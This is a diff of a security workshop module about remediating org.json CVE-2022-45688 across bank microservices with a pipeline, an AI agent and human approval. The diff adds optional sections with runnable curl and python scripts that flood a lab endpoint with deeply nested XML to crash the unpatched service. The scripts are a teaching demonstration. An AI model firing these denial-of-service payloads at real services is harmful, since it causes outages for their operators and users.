@@ -77,7 +77,7 @@ Three ideas run through this module:
 | A Snow incident from detection through deployment, plus agent traces in Tempo and OpenShell
 |===
 
-.How was it done?
+.*How was it done?*
 [%collapsible]
 ====
 To keep the exercise readable, the implementation details are below. Expand to read how it was done.
@@ -198,7 +198,7 @@ image::m3-qa-vs-prod-footer.png["Side by side comparison of QA (patched) and PRO
 . Review the promotion MR — this is the Conforma-gated merge request in `acme-deployment` that promotes the patched image to production. The pipeline attached to the MR has verified the image signature, SLSA provenance, and SBOM presence.
 . Click *Merge* to promote `benefits-mgmt-app` to production.
 
-.How was it done?
+.*How was it done?*
 [%collapsible]
 ====
 To keep the exercise readable, the promotion details are below. Expand to read how it was done.
@@ -280,7 +280,48 @@ You will launch an `org.json` remediation campaign that impacts all four `wire-t
 
 The `org.json` library had an infinite recursion bug (CVE-2022-45688) that allowed a crafted JSON payload to trigger a `StackOverflowError`, crashing the application — a denial-of-service vulnerability. Lightwell's remediation introduces a recursion depth limit of 512 to close this attack vector.
 
-Three of the four `wire-transfer` apps are unaffected by this change. But `wire-transfer-svc` processes deeply nested SWIFT payment messages from a legacy partner integration, and its test suite validates parsing up to a depth of 600. That test will fail — the application is also vulnerable to CVE-2022-45688, but fixing it requires more than just bumping the `pom.xml` because the application legitimately needs to handle documents beyond the new 512 limit.
+Three of the four `wire-transfer` apps are unaffected by this change. But `wire-transfer-svc` has a stress test (`pathologicalNestingStillParses`) that validates parsing up to a depth of 600 — a test added long ago when the bank had no limit on correspondent routing hops. Acme has since instituted a policy of allowing at most 16 hops across partner banks, limiting the realistic business requirement to ~256 levels of nesting. The old test was never updated, and it will fail because the remediated library now caps recursion at 512. The pipeline has no way to know the 600-level test is stale — a failing test is a failing test, and the remediation requires application code changes to handle the new library behavior properly.
+
+.*Optional: Execute a Denial-of-Service attack on the unpatched code before fixing it*
+[%collapsible]
+====
+Before launching the remediation, you can demonstrate CVE-2022-45688 against the unpatched `wire-transfer-svc`. The `/api/swift/parse` endpoint accepts XML and parses it with the vulnerable `org.json` library.
+
+First, confirm the app responds to a normal request. Run this in the *Terminal* tab:
+
+[source,bash,role=execute,subs=attributes+]
+----
+curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  -H "Content-Type: text/xml" \
+  -d "<msg><data>SWIFT-SETTLEMENT</data></msg>"
+----
+
+You should see a JSON response — the app is healthy.
+
+Now send 50 concurrent requests with deeply nested XML (50,000 levels each). This is the DoS attack:
+
+[source,bash,role=execute,subs=attributes+]
+----
+PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
+for i in $(seq 1 50); do
+  curl -sk -o /dev/null --max-time 30 -X POST \
+    "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+    -H "Content-Type: text/xml" -d "$PAYLOAD" &
+done
+echo "Attack launched — waiting for all requests to complete..."
+wait
+echo "Done. Try a normal request now:"
+curl -sk -w "\nHTTP %{http_code}" -X POST \
+  "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
+----
+
+The normal request after the attack may return an error or timeout — the deeply nested XML caused `StackOverflowError` on each request thread, overwhelming the JVM.
+
+To confirm the damage, navigate to *Workloads* → *Pods* in the OpenShift Console, select the `{user}-app` namespace, and find `wire-transfer-svc-prod`. The *Restarts* column should show at least 1 — the pod crashed and was restarted by Kubernetes. Kubernetes can restart crashed pods, and you can add other defensive measures such as horizontal pod autoscaling, rate limiting, and web application firewalls — but a determined attacker sending requests faster than pods can recover can still cause outages. It is better to fix the application to reject hostile input in the first place.
+
+This is CVE-2022-45688: a single attacker with a simple script can crash a production service. The remediation you are about to apply will fix this.
+====
 
 . In the OpenShift Console, navigate to *EagleEye* → *CVE Remediations*.
 +
@@ -337,7 +378,7 @@ At this point, three of the four apps (`wire-transfer-audit`, `wire-transfer-not
 
 === Remediate the Failing App with Agentic AI Assistance
 
-`wire-transfer-svc` is the app that needs more than a version bump. The `org.json` rebuild caps recursion at 512, but `wire-transfer-svc` processes deeply nested SWIFT payment messages from a legacy partner integration and has a test validating parsing up to depth 600. The security fix closed a real vulnerability, but the application legitimately needs to handle documents beyond the new limit.
+`wire-transfer-svc` is the app that needs more than a version bump. The `org.json` rebuild caps recursion at 512, and `wire-transfer-svc` has a legacy stress test that asserts parsing up to depth 600 — from the days before Acme's 16-hop correspondent banking policy, which limits the real business requirement to ~256 levels. The test was never updated. The security fix is correct, but the stale test catches the behavioral change and blocks the merge.
 
 This is where the full automation path proves its value. The CI system caught the behavioral change before it reached production, and now an AI agent will analyze the failure and propose a fix.
 
@@ -347,7 +388,7 @@ This is where the full automation path proves its value. The CI system caught th
 +
 image::m3-eagleeye-wts-failed.png["EagleEye campaign detail for wire-transfer-svc showing failed checks",link=_images/m3-eagleeye-wts-failed.png,window=_images]
 
-. Click the failed *Checks* link. This opens the PipelineRun in the OpenShift Console. In the pipeline graph, select the `run-tests` task to see the test failure — `wire-transfer-svc` expected a recursion depth of 600, but the remediated `org.json` now caps at 512 (the pipeline step technically passes, but this is so that the report-validation step later can report the failure back to the merge request).
+. Click the failed *Checks* link. This opens the PipelineRun in the OpenShift Console. In the pipeline graph, select the `run-tests` task to see the test failure — the legacy stress test expected a recursion depth of 600, but the remediated `org.json` now caps at 512.
 +
 image::m3-pipeline-run-tests-failed.png["The PipelineRun showing the run-tests failure with the recursion depth error",link=_images/m3-pipeline-run-tests-failed.png,window=_images]
 
@@ -376,14 +417,14 @@ The comment also links to the *Plan issue* where the full analysis and proposed 
 * *Affected call sites* — the exact files and line numbers in `wire-transfer-svc` that call into the vulnerable `org.json` methods (e.g., `JSONML.toJSONArray`)
 * *Taint / reachability paths* — a visual graph showing how first-party code reaches the vulnerable sink, and how many call hops each path takes
 * *Attack boundaries* — labels each caller by how it faces the outside world (TEST, INTERNAL, HTTP entrypoint) so you can tell whether the sink is reachable from a real attack surface or only from tests
-* *OpenSpec patch plan* — the class-level changes the agent will make: guard the call to `JSONML.toJSONArray` with depth/size limits, propagate typed failures instead of unchecked parse errors, and flip the stress tests to expect the new behavior
+* *OpenSpec patch plan* — the class-level changes the agent will make: add an application-owned depth limit below the library's hard-stop, guard the call to `JSONML.toJSONArray` with pre-flight validation, propagate typed failures instead of unchecked parse errors, and flip the legacy stress test to expect safe rejection while keeping realistic partner traffic green
 * *OpenVEX* — a machine-readable exploitability attestation that can be consumed by downstream security tooling
 +
 image::m3-remiq-plan-issue.png["The remIQ plan issue showing static analysis findings and proposed fix tasks",link=_images/m3-remiq-plan-issue.png,window=_images]
 +
 At the bottom of the issue, you will see the human gate: `/approve-plan` to let the agent execute the fix, or `/tweak-plan <instructions>` to revise the plan first. Approval happens on the *issue*, not on the merge request.
 
-.How was it done?
+.*How was it done?*
 [%collapsible]
 ====
 To keep the exercise readable, the remIQ details are below. Expand to read how it was done.
@@ -408,7 +449,7 @@ The agent runs in OpenShell — a secure, sandboxed execution environment on Ope
 
 The agent reads the remIQ plan, analyzes the failing test, and begins working on a fix. It may only modify `src/main/` and `src/test/` — a `pom.xml` change is refused and the task fails.
 
-.How are credentials kept isolated from the agent?
+.*How are credentials kept isolated from the agent?*
 [%collapsible]
 ====
 The agent needs to interact with GitLab, the LLM, and TPA — but it never sees the actual credentials. OpenShell uses *provider profiles* that define which endpoints the agent can reach and how credentials are injected. The credential values are stored in the OpenShell gateway — a supervisor sidecar that acts as a network proxy inside the pod. The sandbox itself contains no secrets.
@@ -475,7 +516,7 @@ From EagleEye, click the *Traces* link to open the agent trace in Tempo (Observe
 
 image::m3-tempo-trace.png["Tempo trace showing the agent's spans including LLM calls and tool use",link=_images/m3-tempo-trace.png,window=_images]
 
-.How was it done?
+.*How was it done?*
 [%collapsible]
 ====
 To keep the exercise readable, the OpenShell details are below. Expand to read how it was done.
@@ -497,7 +538,7 @@ image::m3-eagleeye-wts-waiting-merge.png["EagleEye showing wire-transfer-svc wit
 
 NOTE: This section is optional. If the agent successfully fixed the code and the merge request is ready, skip ahead to <<merge-and-deploy>>. If the agent failed, or if you have time and want to explore the human handoff workflow, expand the section below.
 
-.Expand to take over in Dev Spaces
+.*Expand to take over in Dev Spaces*
 [%collapsible]
 ====
 AI agents are powerful but not infallible. There are several reasons the agent might fail to produce a working fix:
@@ -540,7 +581,7 @@ image::m3-devspaces-branch-loaded.png["Dev Spaces IDE showing the agent's branch
 +
 [source,text,subs=attributes+]
 ----
-The org.json remediation capped recursion depth at 512, but this app needs to handle SWIFT messages up to depth 600. The solution branch has a working fix. Cherry-pick the relevant source changes from the solution branch onto this branch, then run mvn verify to confirm all tests pass. Do not modify pom.xml.
+The org.json remediation capped recursion depth at 512. This app has a legacy stress test asserting depth 600 from before Acme's 16-hop correspondent banking policy — the real business requirement is ~256 levels. The solution branch has a working fix that adds an application-owned depth limit of 256 and flips the stress test. Cherry-pick the relevant source changes from the solution branch onto this branch, then run mvn verify to confirm all tests pass. Do not modify pom.xml.
 ----
 +
 image::m3-devspaces-opencode-fix.png["OpenCode applying the fix from the solution branch",link=_images/m3-devspaces-opencode-fix.png,window=_images]
@@ -587,6 +628,50 @@ image::m3-promotion-mrs.png["Promotion merge requests for the wire-transfer apps
 After all promotion MRs are merged, navigate back to *EagleEye* → *CVE Remediations*, select the *Campaigns* tab, and confirm that all four apps show *patched* in both the QA and PROD columns.
 
 image::m3-eagleeye-org-json-all-patched.png["EagleEye campaign showing all four wire-transfer apps patched in QA and PROD",link=_images/m3-eagleeye-org-json-all-patched.png,window=_images]
+
+.*Optional: Re-run the attempted Denial of Service on the patched code*
+[%collapsible]
+====
+If you ran the DoS attack before the remediation, you can now prove it no longer works. Run the same attack against the patched `wire-transfer-svc`:
+
+[source,bash,role=execute,subs=attributes+]
+----
+echo "Normal request (should return JSON):"
+curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  -H "Content-Type: text/xml" \
+  -d "<msg><data>SWIFT-SETTLEMENT</data></msg>"
+echo ""
+echo ""
+echo "Attack request (depth 300 — rejected by application limit):"
+curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  -H "Content-Type: text/xml" \
+  -d "$(python3 -c "print('<a>'*300 + 'x' + '</a>'*300)")"
+----
+
+The normal request returns JSON as before. The deep request now returns HTTP 400 with a controlled error: `"swift xml nesting exceeds application limit of 256"`. The agent added an application-owned depth limit of 256 (below the library's 512 hard-stop) with pre-flight validation — the deeply nested XML is rejected before it ever reaches the parser.
+
+Now re-run the full burst attack:
+
+[source,bash,role=execute,subs=attributes+]
+----
+PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
+for i in $(seq 1 50); do
+  curl -sk -o /dev/null --max-time 30 -X POST \
+    "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+    -H "Content-Type: text/xml" -d "$PAYLOAD" &
+done
+echo "Attack launched — waiting..."
+wait
+echo "Done. Normal request:"
+curl -sk -w "\nHTTP %{http_code}" -X POST \
+  "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
+----
+
+The app stays healthy. Every attack request returns HTTP 400 (controlled rejection), and the normal request after the burst returns HTTP 200 with valid JSON. Navigate to *Workloads* → *Pods* and confirm `wire-transfer-svc-prod` has *zero* new restarts.
+
+Same attacker, same script, same 50 concurrent requests — but now the remediated application rejects hostile input at the boundary instead of crashing.
+====
 
 === Verify in TPA
 
